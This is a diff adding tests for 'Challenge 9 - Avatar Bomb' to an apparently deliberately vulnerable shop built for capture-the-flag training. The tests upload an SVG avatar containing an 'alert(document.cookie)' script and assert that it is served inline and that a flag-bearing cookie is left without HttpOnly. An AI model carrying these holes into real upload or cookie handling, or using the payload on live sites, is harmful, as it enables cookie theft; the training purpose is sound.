@@ -63,3 +63,34 @@ test('8: a stored review runs in the admin bot and steals its cookie (flag 8)', 
   const page = (await new Client(shop.url).get('/products/4')).text;
   assert.ok(page.includes(flag(8)), 'the admin cookie (flag 8) should be stolen and posted back');
 });
+
+// Challenge 9 - Avatar Bomb (an uploaded SVG avatar runs script when opened directly)
+async function uploadAvatar(client, svg) {
+  const fd = new FormData();
+  fd.append('avatar', new Blob([svg], { type: 'image/svg+xml' }), 'avatar.svg');
+  await fetch(`${shop.url}/profile/avatar`, {
+    method: 'POST', redirect: 'manual', headers: { Cookie: client.cookieHeader() }, body: fd,
+  });
+  return (await client.get('/profile')).text.match(/\/uploads\/[A-Za-z0-9._-]+/)[0];
+}
+
+test('9: an uploaded SVG avatar is served inline as image/svg+xml with its script intact', async () => {
+  const c = new Client(shop.url);
+  await c.login('alice', 'alice2026!');
+  const svg = '<svg xmlns="http://www.w3.org/2000/svg"><script>alert(document.cookie)</script></svg>';
+  const url = await uploadAvatar(c, svg);
+  const res = await fetch(`${shop.url}${url}`);
+  assert.match(res.headers.get('content-type'), /image\/svg\+xml/);
+  assert.ok((await res.text()).includes('<script>alert(document.cookie)</script>'), 'the SVG script should be served intact');
+});
+
+test('9: opening an uploaded SVG exposes the secret cookie (flag 9) to its script', async () => {
+  const c = new Client(shop.url);
+  await c.login('bob', 'B0b-the-builder');
+  const url = await uploadAvatar(c, '<svg xmlns="http://www.w3.org/2000/svg"><script>1</script></svg>');
+  const res = await fetch(`${shop.url}${url}`);
+  const cookie = res.headers.getSetCookie().find((x) => x.startsWith('cm_secret='));
+  assert.ok(cookie, 'cm_secret cookie should be set when the SVG is opened');
+  assert.equal(decodeURIComponent(cookie.split(';')[0].slice('cm_secret='.length)), flag(9));
+  assert.ok(!/httponly/i.test(cookie), 'cm_secret must not be HttpOnly, so the SVG script can read it');
+});
